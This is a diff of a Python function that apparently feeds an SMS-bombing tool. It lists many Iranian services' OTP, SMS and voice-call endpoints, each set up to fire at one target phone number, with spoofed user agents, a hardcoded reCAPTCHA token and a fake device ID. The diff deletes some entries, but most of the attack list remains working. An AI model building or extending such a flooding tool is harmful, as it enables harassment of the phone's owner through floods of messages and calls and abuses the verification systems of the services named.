@@ -156,8 +156,7 @@ def get_services(number):
         {"User-Agent": generate_user_agent(), "Accept": "application/json", "content-type": "text/plain"})
 
 
-    # ── snapp (original) ──
-    j("snapp", "https://app.snapp.taxi/api/api-passenger-oauth/v2/otp", {"cellphone": n_plus})
+
 
 
     # =========================================================
@@ -172,26 +171,26 @@ def get_services(number):
     j("zarinplus",        "https://api.zarinplus.com/user/zarinpal-login",                     {"phone_number": f"98{n}"})
     j("tapsi_driver",     "https://api.tapsi.ir/api/v2.2/user",
         {"credential": {"phoneNumber": n0, "role": "DRIVER"}, "otpOption": "SMS"})
-    j("zancoiran",        "https://zancoiran.com:5050/Main/SiteBaseApi/GenerateMobileKey",     {"mobileno": n0})
+
     j("bikoplus",         "https://bikoplus.com/account/check-phone-number",                   {"phoneNumber": n0})
     j("khodro45",         "https://khodro45.com/api/v1/customers/otp/",                        {"mobile": n0})
-    j("rojashop_new",     "https://rojashop.com/api/send-otp-register",                        {"mobile": n0})
+
     j("paklean_download", "https://client.api.paklean.com/download",                           {"tel": n0})
     j("irantic_new",      "https://www.irantic.com/api/login/request",                         {"mobile": n0})
     j("sibbank_new",      "https://api.sibbank.ir/v1/auth/login",                              {"phone_number": n0})
     j("ehteraman_new",    "https://api.ehteraman.com/api/request/otp",                         {"mobile": n0})
     j("iranamlaak_new",   "https://api.iranamlaak.net/authenticate/send/otp/to/mobile/via/sms", {"AgencyMobile": n0})
-    j("sibirani_new",     "https://sandbox.sibirani.ir/api/v1/user/invite",                    {"username": n0})
+
     j("balad_new",        "https://account.api.balad.ir/api/web/auth/login/",                  {"phone_number": n0, "os_type": "W"})
     j("mydigipay_new",    "https://app.mydigipay.com/digipay/api/users/send-sms",
         {"cellNumber": n0, "device": {"deviceId": "a16e6255-17c3-431b-b047-3f66d24c286f",
          "deviceModel": "WEB_BROWSER", "deviceAPI": "WEB_BROWSER", "osName": "WEB"}})
-    j("timcheh_new",      "https://api.timcheh.com/auth/otp/send",                             {"mobile": n0})
-    j("digistyle_new",    "https://www.digistyle.com/users/login-register/",                   {"loginRegister[email_phone]": n0})
+
+
     j("lendo_v2",         "https://api.lendo.ir/api/customer/auth/send-otp",                   {"mobile": n0})
-    j("watchonline_new",  "https://api.watchonline.shop/api/v1/otp/request",                   {"mobile": n0})
-    j("melix_new",        "https://melix.shop/site/api/v1/user/otp",                           {"mobile": n0})
-    j("taaghche_new",     "https://gw.taaghche.com/v4/site/auth/signup",                      {"contact": n0})
+
+
+
     j("tebinja",          "https://www.tebinja.com/api/v1/users",                              {"username": n0})
 
 
@@ -202,8 +201,8 @@ def get_services(number):
         {"phone": n, "g-recaptcha-response": "03AKH6MRGaYQlelcSA/R8S1u1DbQnaEvlsAB17X4IPxVLf9k40V1kgm28kvwcsPiye-TD72H51yuyJiJBjRoJOt87L0BWoXCik2pRRuadnOTo0hWs4fjbrly-RcXo_vvCdmffLRhrjYRf86SN4CuqXqnCSHhJ8sjRwNMTycjcL_uxpZd28V8XDX95BVUOFQzH6lvmeffiHI8KpAQr-8UWvRYjBhLfi-JwJK0BJGJt118q9Em7EMIwuN5kyUXMS2oBjORz2E_TPuVHjq65X_4oTRPxiN2-119XpYeB-AvwXk8q5v7rPunbt1JzUHM_6a_xCtjsFscBbBlpo-VJWzJWZVJpxl9CgZAx8I4bkEquhKjOghnK3mjil3TN2ColewBCGmCnCdNy0tdL6Q53_txJOUFORBx7KGjtV28-n5xkIaKw39r3EMwc__OhPe56LORbTCj6Zjt8uH4y4c03mVEkkoO5-huuxBNiz4_j440c3oAmuuB7A8P4-G2K5cJtDD-PHy1ZTH1WFdN0tJ_cox5-qXwXbOA1btJuJg9lvICRbCxHytO6rfeG39EX1X4VGR43brxzVliub0P9ZWDTJOwnWj6FUAesecp86hEA"})
     j("digikala_call_v2", "https://api.digikala.com/v1/user/authenticate/",
         {"backUrl": "/", "username": n0, "otp_call": "true"})
-    j("paklean_call",     "https://client.api.paklean.com/user/resendVoiceCode",              {"username": n})
-    j("snapp_call",       "https://app.snapp.taxi/api/api-passenger-oauth/v2/otp",            {"cellphone": n_plus})
+
+
 
 
     return services
